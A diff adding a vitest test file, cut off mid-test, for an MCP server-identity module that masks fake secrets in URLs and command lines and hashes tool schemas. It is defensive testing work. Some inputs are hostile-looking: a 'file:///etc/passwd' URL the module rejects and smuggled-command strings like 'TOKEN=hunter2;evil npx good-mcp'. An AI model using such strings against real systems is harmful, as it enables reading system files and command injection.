@@ -1,0 +1,656 @@
+import { describe, expect, it } from 'vitest';
+
+import {
+  canonicalJson, compareMcpTools, isMcpToolName, maskArgv, mcpSchemaHash, mcpServerKey, mcpTargetIsClean, mcpTargetNorm, mcpTools,
+} from './mcp-identity.ts';
+
+// A fake value, put together here so that secret scanners do not take it for a real token.
+const fakeTail = 'FAKEfakeFAKEfake1234';
+const fakeGitlab = `glpat-${fakeTail}` as const;
+
+// The first 12 hex digits of each value's sha256, worked out with Python's hashlib, not with this file.
+const labels = {
+  '0f8fad5b-d9cb-469f-a165-70867728950e': 'c812e1edb644',
+  'd41d8cd98f00b204e9800998ecf8427e': 'f215faf9d88b',
+  'QkFzZTY0TG9va2luZ1Rva2VuVmFsdWVIZXJl': '1b427014c27e',
+  'ntn_FAKEfakeFAKEfake1234': '55518aee4cb9',
+  'ghp_FAKEfakeFAKEfake1234': 'fec710f66df0',
+  'gho_FAKEfakeFAKEfake1234': 'aad1b1d8db3d',
+  'github_pat_FAKEfakeFAKEfake1234': '67cb91d4805d',
+  [fakeGitlab]: '2d70ee25e467',
+  'sk-FAKEfakeFAKEfake1234': '7f42c472cf6f',
+  'sk_live_FAKEfakeFAKEfake1234': '0016445f6193',
+  'rk_test_FAKEfakeFAKEfake1234': '12b43466fb47',
+  'whsec_FAKEfakeFAKEfake1234': '235289240efe',
+  'xoxb-FAKEfakeFAKEfake1234': 'c3b098429bf9',
+  'xapp-FAKEfakeFAKEfake1234': 'f290858d893c',
+  'AKIAFAKEfakeFAKEfake1234': 'd92ebd37e112',
+  'AIzaFAKEfakeFAKEfake1234': '1239fe309553',
+  'ya29.FAKEfakeFAKEfake1234': 'd9615b213107',
+  'GOCSPX-FAKEfakeFAKEfake1234': '299584d73ea8',
+  'eyJGQUtF.eyJGQUtF.FAKEFAKE': '34d0d4f2c618',
+  'FAKE.value.of.20.characters': '8463f94fca1c',
+  'a94a8fe5ccb19ba61c4c0873d391e987982fbbd3': '168601827c50',
+};
+const label = (value: keyof typeof labels) => '[secret:' + labels[value] + ']';
+const http = (url: string) => mcpTargetNorm({ transport: 'http', url });
+
+describe('canonicalJson', () => {
+  it('sorts keys at every level, keeps the order of lists and writes no white space', () => {
+    expect(canonicalJson({ b: [2, { d: null, c: 'x y' }], a: true })).toBe('{"a":true,"b":[2,{"c":"x y","d":null}]}');
+  });
+  it('refuses what JSON cannot hold and very deep values', () => {
+    expect(() => canonicalJson({ a: undefined })).toThrow();
+    expect(() => canonicalJson(NaN)).toThrow();
+    let deep: unknown = 1;
+    for (let level = 0; level < 100_000; level++) deep = [deep];
+    expect(() => canonicalJson(deep)).toThrow('JSON nested too deep');
+  });
+});
+
+describe('target of a remote server', () => {
+  it('lower-cases scheme and host, writes the port, and keeps the path as it is', async () => {
+    expect(await http('HTTPS://MCP.Example.COM/Mcp/a%20b')).toBe('https://mcp.example.com:443/Mcp/a%20b');
+    expect(await http('https://例子.test:8443/mcp')).toBe('https://xn--fsqu00a.test:8443/mcp');
+    expect(await http('http://localhost/mcp')).toBe('http://localhost:80/mcp');
+    expect(await http('http://127.0.0.1:3000/mcp')).toBe('http://127.0.0.1:3000/mcp');
+  });
+  it('leaves out the query, the fragment and user:password', async () => {
+    expect(await http('https://me:FAKE-pass@mcp.example.com/mcp?token=FAKE-query#FAKE-part')).toBe('https://mcp.example.com:443/mcp');
+  });
+  it('accepts http only for this computer, and nothing but http and https', async () => {
+    for (const url of ['http://mcp.example.com/mcp', 'http://localhost.example.com/', 'file:///etc/passwd', 'ws://localhost/', 'not a url', '']) {
+      expect(await http(url), url).toBeNull();
+    }
+  });
+  it('masks a pass code in the path: UUID, 32 hex digits, a long token and a known key shape', async () => {
+    for (const code of ['0f8fad5b-d9cb-469f-a165-70867728950e', 'd41d8cd98f00b204e9800998ecf8427e', 'QkFzZTY0TG9va2luZ1Rva2VuVmFsdWVIZXJl', 'ntn_FAKEfakeFAKEfake1234'] as const) {
+      expect(await http('https://hooks.example.com/in/' + code + '/mcp')).toBe('https://hooks.example.com:443/in/' + label(code) + '/mcp');
+    }
+    const words = 'https://example.com:443/company-knowledge-base-search-server/mcp';
+    expect(await http(words)).toBe(words);
+  });
+});
+
+describe('command of a local server', () => {
+  it('masks known key shapes with a label, so two keys stay two servers', async () => {
+    const keys = [
+      'ntn_FAKEfakeFAKEfake1234', 'ghp_FAKEfakeFAKEfake1234', 'gho_FAKEfakeFAKEfake1234', 'github_pat_FAKEfakeFAKEfake1234',
+      fakeGitlab, 'sk-FAKEfakeFAKEfake1234', 'sk_live_FAKEfakeFAKEfake1234', 'rk_test_FAKEfakeFAKEfake1234',
+      'whsec_FAKEfakeFAKEfake1234', 'xoxb-FAKEfakeFAKEfake1234', 'xapp-FAKEfakeFAKEfake1234', 'AKIAFAKEfakeFAKEfake1234',
+      'AIzaFAKEfakeFAKEfake1234', 'ya29.FAKEfakeFAKEfake1234', 'GOCSPX-FAKEfakeFAKEfake1234', 'eyJGQUtF.eyJGQUtF.FAKEFAKE',
+    ] as const;
+    for (const key of keys) expect(await maskArgv(['npx', 'VALUE=' + key]), key).toEqual(['npx', 'VALUE=' + label(key)]);
+    expect(await maskArgv(['Authorization: Bearer FAKE.value.of.20.characters'])).toEqual(['Authorization: Bearer ' + label('FAKE.value.of.20.characters')]);
+    expect(await maskArgv(['npx', '-y', 'task-runner@1.2.3'])).toEqual(['npx', '-y', 'task-runner@1.2.3']);
+  });
+  it('gives no label to a value under 20 characters or after Basic: a short password could be guessed from it', async () => {
+    expect(await maskArgv(['Bearer fakepw1', 'sk-FAKE1', 'ntn_' + 'F'.repeat(15)])).toEqual(['Bearer [secret]', '[secret]', '[secret]']);
+    expect(await maskArgv(['ntn_' + 'F'.repeat(16)])).toEqual([expect.stringMatching(/^\[secret:[0-9a-f]{12}\]$/)]);
+    expect(await maskArgv(['Authorization: Basic ZmFrZTpmYWtlLXBhc3N3b3JkLW9mLW1pbmU='])).toEqual(['Authorization: Basic [secret]']);
+    expect(await http('https://mcp.example.com/sk-FAKE1/mcp')).toBe('https://mcp.example.com:443/[secret]/mcp');
+  });
+  it('masks a value a person chose without a label, in both forms of the flag', async () => {
+    const flags = [
+      '--api-key', '--token', '--password', '--secret', '--auth-token', '--client-secret', '--accessToken', '--API_KEY', '-key', '--passwd', '--pwd',
+      '--passphrase', '--apikey', '--pat', '--auth', '--credential', '--credentials', '--token2',
+    ];
+    for (const flag of flags) {
+      expect(await maskArgv(['run', flag, 'hunter2', 'x'])).toEqual(['run', flag, '[secret]', 'x']);
+      expect(await maskArgv(['run', flag + '=hunter2', 'x'])).toEqual(['run', flag + '=[secret]', 'x']);
+    }
+  });
+  it('judges a name by its last word, so a setting that is no key still tells two servers apart', async () => {
+    const plain = ['--max-tokens', '4096', '--token-file', '/a/b', '--key-id=7', '--monkey', 'x', '--no-auth', 'files-mcp', '--keyboard=us'];
+    expect(await maskArgv(plain)).toEqual(plain);
+  });
+  it('masks the next argument too when the masked one looks like a flag', async () => {
+    expect(await maskArgv(['--auth', '--token', 'hunter2', 'x'])).toEqual(['--auth', '[secret]', '[secret]', 'x']);
+  });
+  it('masks name=value by the same names, also inside another flag', async () => {
+    expect(await maskArgv(['docker', 'run', '-e', 'DB_PASSWORD=hunter2', '-e', 'PGPASSWORD=hunter2', '--env=API_KEY=hunter2', '-e', 'LEVEL=info', 'img']))
+      .toEqual(['docker', 'run', '-e', 'DB_PASSWORD=[secret]', '-e', 'PGPASSWORD=[secret]', '--env=API_KEY=[secret]', '-e', 'LEVEL=info', 'img']);
+  });
+  it('keeps only the name of a header, whatever it is called', async () => {
+    expect(await maskArgv(['--header', 'X-Any: hunter2', '-H', 'Accept:hunter2', '--header=X-Any: hunter2', '-HX-Any: hunter2', '-H', 'hunter2', 'x']))
+      .toEqual(['--header', 'X-Any: [secret]', '-H', 'Accept:[secret]', '--header=X-Any: [secret]', '-HX-Any: [secret]', '-H', '[secret]', 'x']);
+  });
+  it.each([
+    ['https://me:hunter2@h.test/sse/x?b=hunter2&token=hunter2', 'https://h.test/sse/x?b=[secret]&token=[secret]'],
+    ['postgresql://me:hunter2@db.test:5432/main', 'postgresql://db.test:5432/main'],
+    ['postgresql://me:hunt/er2@db.test/main', 'postgresql://db.test/main'],
+    ['postgresql://me:hunt#er2@db.test/main', 'postgresql://db.test/main'],
+    ['jdbc:sqlserver://db.test:1433;user=me;password=hunter2;x=1', 'jdbc:sqlserver://db.test:1433;user=me;password=[secret];x=1'],
+    ['{"url":"https://me:hunter2@h.test/x?k=hunter2","n":1}', '{"url":"https://h.test/x?k=[secret]","n":1}'],
+    ['https://h.test/in/0f8fad5b-d9cb-469f-a165-70867728950e/mcp', 'https://h.test/in/' + label('0f8fad5b-d9cb-469f-a165-70867728950e') + '/mcp'],
+    ['git+https://h.test/o/r.git#a94a8fe5ccb19ba61c4c0873d391e987982fbbd3', 'git+https://h.test/o/r.git#' + label('a94a8fe5ccb19ba61c4c0873d391e987982fbbd3')],
+    ['git+https://h.test/o/r.git#subdirectory=a/b&token=hunter2', 'git+https://h.test/o/r.git#subdirectory=a/b&token=[secret]'],
+    ['git+https://h.test/o/r.git#Feature/x', 'git+https://h.test/o/r.git#Feature/x'],
+    ['https://H.test/@scope/pkg', 'https://H.test/@scope/pkg'],
+    ['mongodb://a.test:1,b.test:2/main', 'mongodb://a.test:1,b.test:2/main'],
+    ['http://[::1]:3000/mcp', 'http://[::1]:3000/mcp'],
+  ])('takes the keys out of the URL in %s and leaves the rest as written', async (url, masked) => {
+    expect(await maskArgv(['npx', url])).toEqual(['npx', masked]);
+    expect(await maskArgv(['npx', '--url=' + url])).toEqual(['npx', '--url=' + masked]);
+  });
+  it('masks the text after sh -c word by word, so another command is another server', async () => {
+    const masked = async (text: string) => (await maskArgv(['sh', '-c', text]))[2];
+    expect(await masked('TOKEN=hunter2 npx good-mcp')).toBe('TOKEN=[secret] npx good-mcp');
+    expect(await masked('TOKEN=hunter2;evil npx good-mcp')).toBe('TOKEN=[secret];evil npx good-mcp');
+    expect(await masked('npx x --password "hunter2 hunter2" --header "X-Any: hunter2"')).toBe('npx x --password "[secret]" --header "X-Any: [secret]"');
+    expect(await masked('TOKEN="hunter2 hunter2')).toBe('[secret]');
+  });
+  it('changes nothing when a masked command is masked again', async () => {
+    const parts = ['a', '=', '&', '?', '#', '/', ':', '@', ';', ' ', '"', "'", '(', 'pg://', 'https://', 'token', '--auth', '-H', '-c', 'x=', 'Bearer ', 'sk-',
+      'ghp_', '[secret]', '[secret:0123456789ab]', '%20', '-----BEGIN PRIVATE KEY-----', 'A1b2C3d4E5f6G7h8I9j0K1l2M3n4O5p6Q7r8'];
+    let seed = 1; // a fixed row of numbers: the same 5000 commands every time
+    const pick = (count: number) => (seed = (seed * 48_271) % 2_147_483_647) % count;
+    for (let round = 0; round < 5000; round++) {
+      const argv = Array.from({ length: 1 + pick(3) }, () => Array.from({ length: 1 + pick(7) }, () => parts[pick(parts.length)]).join(''));
+      const once = await maskArgv(argv);
+      expect(await maskArgv(once), JSON.stringify(argv)).toEqual(once);
+    }
+  });
+  it('is the whole list of arguments as JSON', async () => {
+    expect(await mcpTargetNorm({ transport: 'stdio', argv: ['npx', 'a b', '"c"'] })).toBe('["npx","a b","\\"c\\""]');
+  });
+});
+
+describe('command of a local server, after the pre-review', () => {
+  const uuid = '0f8fad5b-d9cb-469f-a165-70867728950e';
+  it('masks a value under a key name inside a JSON argument, also deeper down', async () => {
+    expect(await maskArgv(['npx', '--config', '{"apiKey":"' + uuid + '"}'])).toEqual(['npx', '--config', '{"apiKey":"[secret]"}']);
+    expect(await maskArgv(['npx', '--config={ "braveApiKey": "BSAfake1" }'])).toEqual(['npx', '--config={"braveApiKey":"[secret]"}']);
+    const nested = '{"auth":{"type":"bearer","token":"x"},"servers":[{"password":"p","host":"h"}],"token":["a",1],"maxTokens":2,"apiKey":null,"pwd":false}';
+    expect(await maskArgv([nested])).toEqual([
+      '{"auth":{"type":"[secret]","token":"[secret]"},"servers":[{"password":"[secret]","host":"h"}],"token":["[secret]","[secret]"],"maxTokens":2,"apiKey":null,"pwd":false}',
+    ]);
+    // true and false stay: they choose how the server runs, so they still tell two servers apart.
+    expect(await maskArgv(['{"auth":true}'])).not.toEqual(await maskArgv(['{"auth":false}']));
+    // A name stays a name, and a key used as a name is masked.
+    expect(await maskArgv(['{"__proto__":{"token":"x"},"ghp_FAKEfakeFAKEfake1234":1}']))
+      .toEqual(['{"__proto__":{"token":"[secret]"},"' + label('ghp_FAKEfakeFAKEfake1234') + '":1}']);
+    expect(await maskArgv(['[' + '['.repeat(40) + '"x"' + ']'.repeat(40) + ']'])).toEqual([expect.stringContaining('"[secret]"')]);
+  });
+  it('masks a pass code of 32 characters or more standing alone, but not a flag, a path, a package or plain words', async () => {
+    expect(await maskArgv(['srv', uuid, '--id=' + uuid, '{"id":"' + uuid + '"}', 'QkFzZTY0TG9va2luZ1Rva2VuVmFsdWVIZXJl']))
+      .toEqual(['srv', label(uuid), '--id=' + label(uuid), '{"id":"' + label(uuid) + '"}', label('QkFzZTY0TG9va2luZ1Rva2VuVmFsdWVIZXJl')]);
+    const plain = ['company-knowledge-base-search-server', 'Company_Knowledge_Base_Search_Server', '--company-knowledge-base-search-server-1',
+      '/opt/servers/company-knowledge/search-server-1.js', '@modelcontextprotocol/server-filesystem', 'ghcr.io/acme/mcp-server:1.2.3-beta.4'];
+    expect(await maskArgv(plain)).toEqual(plain);
+  });
+  it('finds Bearer and Basic over the whole text after sh -c, where the key is the next word', async () => {
+    const masked = async (text: string) => (await maskArgv(['sh', '-c', text]))[2];
+    expect(await masked('curl -H Authorization: Bearer FAKE.value.of.20.characters https://h.test'))
+      .toBe('curl -H Authorization:[secret] Bearer ' + label('FAKE.value.of.20.characters') + ' https://h.test');
+    expect(await masked('export AUTH=Basic ZmFrZTpmYWtl; run')).toBe('export AUTH=[secret] [secret]; run');
+    expect(await masked('run --bearer-header Bearer fakepw1; next')).toBe('run --bearer-header Bearer [secret]; next');
+    expect(await maskArgv(['{"h":"Bearer fakepw1"}'])).toEqual(['{"h":"Bearer [secret]"}']);
+  });
+  it.each(['#', '?', ';'])('reads a database password with %s in it as a password, as libpq does', async (sign) => {
+    for (const password of ['12345678', '5432']) {
+      const url = 'postgresql://me:' + password + sign + 'fake@db.example.test/main';
+      expect(await maskArgv(['pg', url, '--url=' + url])).toEqual(['pg', 'postgresql://db.example.test/main', '--url=postgresql://db.example.test/main']);
+    }
+  });
+  it('keeps the web reading of user:password and the settings of sqlserver://', async () => {
+    expect(await maskArgv(['https://h.test:8443?email=a@b.test'])).toEqual(['https://h.test:8443?email=[secret]']);
+    expect(await maskArgv(['sqlserver://db.test;user=a@b.test;password=hunter2']))
+      .toEqual(['sqlserver://db.test;user=a@b.test;password=[secret]']);
+  });
+  it('changes nothing when a masked URL is masked again, also when a mask makes a part 32 characters long', async () => {
+    for (const url of ['https://h.test/KnowledgeGateway;apikey=ab12', 'https://h.test/v2/CompanyWikiSearch;token=a1', 'https://h.test/some_long_database_password=ab']) {
+      const once = await http(url) ?? '';
+      expect(await http(once), url).toBe(once);
+      expect(await mcpTargetIsClean('http', once), url).toBe(true);
+      const stdio = await mcpTargetNorm({ transport: 'stdio', argv: ['npx', url] }) ?? '';
+      expect(await mcpTargetIsClean('stdio', stdio), url).toBe(true);
+    }
+    expect(await http('https://h.test/KnowledgeGateway;apikey=ab12')).toBe('https://h.test:443/KnowledgeGateway;apikey=[secret]');
+  });
+  it('reads a # comment after sh -c as a comment, so a quote in it changes nothing', async () => {
+    const masked = async (text: string) => (await maskArgv(['sh', '-c', text]))[2];
+    expect(await masked("TOKEN=hunter2 npx good-mcp # it's ok")).toBe("TOKEN=[secret] npx good-mcp # it's ok");
+    expect(await masked("TOKEN=hunter2 npx evil-mcp # it's ok")).toBe("TOKEN=[secret] npx evil-mcp # it's ok");
+    expect(await masked('npx a#b # TOKEN=hunter2\nnpx c')).toBe('npx a#b # TOKEN=[secret]\nnpx c');
+  });
+  it('masks key names written as one word, and only those', async () => {
+    for (const name of ['SECRETKEY', 'ACCESSKEY', 'MINIO_SECRETKEY', 'PRIVATEKEY', 'MYSQLPWD', 'SIGNINGKEY', 'secretaccesskey']) {
+      expect(await maskArgv(['x', name + '=hunter2', '--' + name.toLowerCase(), 'hunter2']), name)
+        .toEqual(['x', name + '=[secret]', '--' + name.toLowerCase(), '[secret]']);
+    }
+    const plain = ['--monkey', 'x', '--hotkey', 'F1', 'SORTKEY=name', '--sshkey-file', '/a'];
+    expect(await maskArgv(plain)).toEqual(plain);
+  });
+  it.each([['bash', '-lc'], ['cmd', '/c'], ['pwsh', '-Command'], ['sh', '-ec']])('masks the command after %s %s word by word', async (shell, flag) => {
+    expect(await maskArgv([shell, flag, 'TOKEN=hunter2 npx good-mcp'])).toEqual([shell, flag, 'TOKEN=[secret] npx good-mcp']);
+  });
+  it('keeps only the header name after --headers, and nothing when the name itself is a key', async () => {
+    expect(await maskArgv(['x', '--headers', 'X-Any: hunter2', '-H', 'ghp_FAKEfakeFAKEfake1234: hunter2']))
+      .toEqual(['x', '--headers', 'X-Any: [secret]', '-H', '[secret]']);
+  });
+  it.each([
+    ['https://ghp_FAKEfakeFAKEfake1234.example.test/mcp', /^https:\/\/\[secret:[0-9a-f]{12}\]\/mcp$/],
+    ['https://h.test/x?ghp_FAKEfakeFAKEfake1234=1', /^https:\/\/h\.test\/x\?\[secret:[0-9a-f]{12}\]=\[secret\]$/],
+    ['https://h.test/x?' + uuid, new RegExp('^https://h\\.test/x\\?\\[secret:' + labels[uuid] + '\\]$')],
+    ['https://h.test/x?' + uuid + '=1', new RegExp('^https://h\\.test/x\\?\\[secret:' + labels[uuid] + '\\]=\\[secret\\]$')],
+    ['jdbc:sqlserver://;serverName=db.test;pwd=hunter2x', /^jdbc:sqlserver:\/\/;serverName=db\.test;pwd=\[secret\]$/],
+  ])('masks a key in the host, a query name and a query item without =, and reads a leading ; as settings: %s', async (url, masked) => {
+    expect((await maskArgv([url]))[0]).toMatch(masked);
+  });
+  it('lets plain words be 20 letters long, and no longer', async () => {
+    expect(await http('https://h.test/abcdefghijklmnopqrst-abcdefghijkl')).toBe('https://h.test:443/abcdefghijklmnopqrst-abcdefghijkl');
+    expect(await http('https://h.test/abcdefghijklmnopqrstu-abcdefghijk')).toMatch(/^https:\/\/h\.test:443\/\[secret:[0-9a-f]{12}\]$/);
+  });
+});
+
+describe('mcpTargetIsClean (the check the server repeats)', () => {
+  it('accepts every target this file makes', async () => {
+    for (const url of ['https://mcp.example.com/mcp?token=x', 'https://hooks.example.com/0f8fad5b-d9cb-469f-a165-70867728950e', 'http://localhost']) {
+      const target = await http(url) ?? '';
+      expect(await mcpTargetIsClean('http', target), target).toBe(true);
+    }
+    const stdio = await mcpTargetNorm({ transport: 'stdio', argv: ['npx', '--token', 'x', '--secret=y', 'ntn_FAKE1', 'Bearer FAKE'] }) ?? '';
+    expect(await mcpTargetIsClean('stdio', stdio)).toBe(true);
+  });
+  it('refuses a key that is still there and a target in another form', async () => {
+    for (const target of ['https://mcp.example.com:443/ntn_FAKE1', 'https://mcp.example.com:443/mcp?token=x', 'https://mcp.example.com/mcp']) {
+      expect(await mcpTargetIsClean('http', target), target).toBe(false);
+    }
+    for (const target of ['["npx","ntn_FAKE1"]', '["npx","--token","x"]', '["npx", "a"]', '[]', '"npx"', '[1]', 'npx']) {
+      expect(await mcpTargetIsClean('stdio', target), target).toBe(false);
+    }
+  });
+});
+
+describe('server_key', () => {
+  it('is the first 32 hex digits of sha256(transport, new line, target)', async () => {
+    expect(await mcpServerKey('http', 'https://a.test:443/mcp')).toBe('7988408d7450371ae6708d6412e74bfd');
+    expect(await mcpServerKey('sse', 'https://a.test:443/mcp')).not.toBe(await mcpServerKey('http', 'https://a.test:443/mcp'));
+  });
+});
+
+describe('tools', () => {
+  const tool = { name: 'search', description: 'Finds pages', inputSchema: { type: 'object', properties: { q: { type: 'string' } } }, annotations: { readOnlyHint: true } };
+
+  it('refuses a tool name with a double underscore or outside the MCP format', () => {
+    for (const name of ['search', 'a_b', 'a.b-c', 'x'.repeat(128)]) expect(isMcpToolName(name), name).toBe(true);
+    for (const name of ['a__b', '__a', '', 'a b', 'a/b', '搜尋', 'a\n', 'x'.repeat(129)]) expect(isMcpToolName(name), name).toBe(false);
+  });
+  it('schema_hash changes with one word of the description', async () => {
+    // sha256 of {"annotations":…,"description":…,"inputSchema":…,"name":…}, worked out with shasum.
+    expect(await mcpSchemaHash(tool)).toBe('077dd6216c53339817e3246b2995875d552ca5b9daed036e4efa2890f30dde96');
+    expect(await mcpSchemaHash({ ...tool, description: 'Finds page' })).not.toBe(await mcpSchemaHash(tool));
+  });
+  it('schema_hash changes with the input schema, the annotations and a missing description', async () => {
+    const hashes = await Promise.all([
+      tool, { ...tool, inputSchema: { type: 'object' } }, { ...tool, annotations: { readOnlyHint: false } }, { ...tool, description: '' },
+      { name: tool.name, inputSchema: tool.inputSchema, annotations: tool.annotations },
+    ].map(mcpSchemaHash));
+    expect(new Set(hashes).size).toBe(5);
+  });
+  it('schema_hash is the same for another order of keys', async () => {
+    const turned = { annotations: { readOnlyHint: true }, inputSchema: { properties: { q: { type: 'string' } }, type: 'object' }, description: 'Finds pages', name: 'search' };
+    expect(await mcpSchemaHash(turned)).toBe(await mcpSchemaHash(tool));
+  });
+  it('gives no identity to a bad name, a name listed twice or a schema too deep to hash', async () => {
+    let deep: unknown = {};
+    for (let level = 0; level < 100; level++) deep = { deep };
+    const read = await mcpTools([tool, { name: 'a__b' }, { name: 'twice' }, { name: 'twice', description: 'other' }, { name: 'deep', inputSchema: deep }]);
+    expect(read.tools).toEqual([{ tool: 'search', schema_hash: await mcpSchemaHash(tool) }]);
+    expect(read.refused).toEqual([
+      { index: 1, reason: 'bad_name' }, { index: 2, reason: 'duplicate_name' }, { index: 3, reason: 'duplicate_name' }, { index: 4, reason: 'bad_schema' },
+    ]);
+  });
+  it('compares lists as added, removed and changed, and says nothing about the tool’s own read-only mark', async () => {
+    const list = async (...tools: Parameters<typeof mcpTools>[0]) => (await mcpTools(tools)).tools;
+    const accepted = await list(tool, { name: 'old' }, { name: 'same' });
+    const now = await list({ name: 'same' }, { ...tool, annotations: { readOnlyHint: false } }, { name: 'new', annotations: { readOnlyHint: true } });
+    expect(compareMcpTools(accepted, now)).toEqual({ added: ['new'], removed: ['old'], changed: ['search'] });
+    expect(compareMcpTools(accepted, [...accepted].reverse())).toEqual({ added: [], removed: [], changed: [] });
+  });
+});
+
+describe('cookies, session ids and the mysql -p', () => {
+  it('masks cookies and session ids, not session alone', async () => {
+    expect(await maskArgv(['x', '--cookie', 'sid=FAKE1', '--set-cookie=FAKE2', 'COOKIE=FAKE3', 'SESSIONID=FAKE4', 'SESSION_ID=FAKE5',
+      '--session-token', 'FAKE6', '--session', 'work', '--cookie-jar', 'jar.txt']))
+      .toEqual(['x', '--cookie', '[secret]', '--set-cookie=[secret]', 'COOKIE=[secret]', 'SESSIONID=[secret]', 'SESSION_ID=[secret]',
+        '--session-token', '[secret]', '--session', 'work', '--cookie-jar', 'jar.txt']);
+    // Masked again, it stays as it is.
+    expect(await maskArgv(['x', 'SESSION_ID=[secret]', '--cookie', '[secret]'])).toEqual(['x', 'SESSION_ID=[secret]', '--cookie', '[secret]']);
+  });
+  it('masks the password after -p in the mysql and mariadb tools, glued or as the next word', async () => {
+    expect(await maskArgv(['mysql', '-uroot', '-pFAKEpass', 'main'])).toEqual(['mysql', '-uroot', '-p[secret]', 'main']);
+    expect(await maskArgv(['/usr/local/bin/mysqldump', '-p', 'FAKEpass', '-P3306'])).toEqual(['/usr/local/bin/mysqldump', '-p', '[secret]', '-P3306']);
+    expect(await maskArgv(['sh', '-c', 'mariadb -pFAKEpass -h db.test && mariadb-dump -p FAKEpass']))
+      .toEqual(['sh', '-c', 'mariadb -p[secret] -h db.test && mariadb-dump -p [secret]']);
+    expect(await maskArgv(['mysql', '-p[secret]'])).toEqual(['mysql', '-p[secret]']);
+  });
+  it('leaves -p alone in other tools, where it is often a port', async () => {
+    expect(await maskArgv(['server', '-p', '8080', '-p9090'])).toEqual(['server', '-p', '8080', '-p9090']);
+    expect(await maskArgv(['sh', '-c', 'serve -p 8080'])).toEqual(['sh', '-c', 'serve -p 8080']);
+  });
+});
+
+describe('after the second review', () => {
+  const same = async (argv: string[]) => {
+    const once = await maskArgv(argv);
+    expect(await maskArgv(once)).toEqual(once);
+    expect(await mcpTargetIsClean('stdio', await mcpTargetNorm({ transport: 'stdio', argv }) ?? '')).toBe(true);
+    return once;
+  };
+  const key = async (argv: string[]) => mcpServerKey('stdio', await mcpTargetNorm({ transport: 'stdio', argv }) ?? '');
+  it('masks a Bearer key in quotes or with |; & in it, but not a --flag after Bearer', async () => {
+    expect(await same(['x', 'Bearer "FAKEpw123456"', "Bearer 'FAKEpw1'"])).toEqual(['x', 'Bearer "[secret]"', "Bearer '[secret]'"]);
+    expect(await same(['x', 'AUTH_HEADER=Bearer 1|FAKEpw1', 'Bearer 1;FAKE&pw'])).toEqual(['x', 'AUTH_HEADER=Bearer [secret]', 'Bearer [secret]']);
+    expect(await same(['x', 'Bearer --token-file', 'f'])).toEqual(['x', 'Bearer --token-file', 'f']);
+    expect(await same(['x', 'Bearer\nFAKEpw1'])).toEqual(['x', 'Bearer\nFAKEpw1']);
+  });
+  it('keeps the \\ before a quote after sh -c, so another command is still another server', async () => {
+    const good = ['bash', '-lc', 'echo \\"Bearer $T\\" ; TOKEN=x npx good-mcp'];
+    expect(await same(good)).toEqual(['bash', '-lc', 'echo \\"Bearer [secret]\\" ; TOKEN=[secret] npx good-mcp']);
+    expect(await key(good)).not.toBe(await key(['bash', '-lc', 'echo \\"Bearer $T\\" ; TOKEN=x npx evil-mcp']));
+    expect(await same(['sh', '-c', 'echo "Bearer $T" | jq'])).toEqual(['sh', '-c', 'echo "Bearer [secret]" | jq']);
+  });
+  it('reads a "port" that is no port as a password, and; settings only in sqlserver://', async () => {
+    expect(await same(['srv', 'https://me:12345678#FAKE@h.test/', 'https://me:65536#FAKE@h.test/'])).toEqual(['srv', 'https://h.test/', 'https://h.test/']);
+    expect(await same(['x', 'postgresql://me:12345678;a=FAKE@db.test/main', 'postgresql://me:1234;a=FAKE@db.test/main',
+      'postgresql://me:12345678/FAKE@db.test/main'])).toEqual(['x', 'postgresql://db.test/main', 'postgresql://db.test/main', 'postgresql://db.test/main']);
+    // A real port stays, and so does what a browser reads as the fragment.
+    expect(await same(['srv', 'https://h.test:65535/mcp', 'https://a:8080#x@h.test/'])).toEqual(['srv', 'https://h.test:65535/mcp', 'https://a:8080#x@h.test/']);
+    expect(await same(['sqlserver://db.test;user=a@b.test;password=FAKE'])).toEqual(['sqlserver://db.test;user=a@b.test;password=[secret]']);
+  });
+  it('reads every web scheme the browser way and other schemes the libpq way', async () => {
+    for (const scheme of ['ws', 'wss', 'ftp', 'git+https', 'http']) expect(await same([scheme + '://a#x@h.test/'])).toEqual([scheme + '://a#x@h.test/']);
+    expect(await same(['foo://a#x@h.test/'])).toEqual(['foo://h.test/']);
+  });
+  it('keeps the digits of a JSON number, so two ids are two servers', async () => {
+    const config = (id: string) => ['x', '--config', '{"guildId": ' + id + ', "apiKey": 12, "n": [1.50, "s", true, null]}'];
+    expect(await same(config('123456789012345678'))).toEqual(['x', '--config', '{"guildId":123456789012345678,"apiKey":"[secret]","n":[1.50,"s",true,null]}']);
+    expect(await key(config('123456789012345678'))).not.toBe(await key(config('123456789012345679')));
+    // A string is never read as a number, and a name masked alike twice is one name, as JSON.parse reads it again.
+    expect(await same(['x', '{"a":"12","b":12}'])).toEqual(['x', '{"a":"12","b":12}']);
+    expect(await same(['x', '{"sk-FAKE1":1,"sk-FAKE2":2,"__proto__":{"x":1}}'])).toEqual(['x', '{"[secret]":2,"__proto__":{"x":1}}']);
+  });
+  it('starts the mysql -p rule at the program, not at a flag value', async () => {
+    const db = (port: string) => ['npx', 'db-mcp', '--type', 'mysql', '-p', port];
+    expect(await same(db('3306'))).toEqual(db('3306'));
+    expect(await key(db('3306'))).not.toBe(await key(db('3307')));
+    for (const tool of ['mysql.exe', 'MySQL.EXE', 'mysqladmin', 'C:\\tools\\mysql.exe', '/opt/bin/mariadb']) {
+      expect(await same([tool, '-p', 'FAKEpw1'])).toEqual([tool, '-p', '[secret]']);
+    }
+    expect(await same(['docker', 'exec', 'db', 'mysql', '-pFAKEpw1'])).toEqual(['docker', 'exec', 'db', 'mysql', '-p[secret]']);
+  });
+  it('reads JSON after -c as JSON and # after cmd /c as a letter', async () => {
+    expect(await same(['tool', '-c', '{"apiKey": "FAKEpw1"}'])).toEqual(['tool', '-c', '{"apiKey":"[secret]"}']);
+    expect(await same(['cmd', '/c', 'run #x --token FAKEpw1'])).toEqual(['cmd', '/c', 'run #x --token [secret]']);
+    expect(await same(['cmd', '/c', 'tool --token #FAKEpw1'])).toEqual(['cmd', '/c', 'tool --token [secret]']);
+    // After sh -c the same # starts a comment, which is no word of the command.
+    expect(await same(['sh', '-c', 'run #x --token FAKEpw1'])).toEqual(['sh', '-c', 'run #x --token FAKEpw1']);
+  });
+  it('reads JSON across lines after -c as commands, so another program is another server', async () => {
+    const multi = (server: string) => ['sh', '-c', '{\n"token"\n:\n"' + server + '"\n}'];
+    expect(await same(multi('good-mcp'))).toEqual(multi('good-mcp'));
+    expect(await key(multi('good-mcp'))).not.toBe(await key(multi('evil-mcp')));
+    // Also after a shell this code does not know by name (nushell): the line break alone says it is commands.
+    const nu = (server: string) => ['nu', '-c', '{\n"token"\n:\n"' + server + '"\n}'];
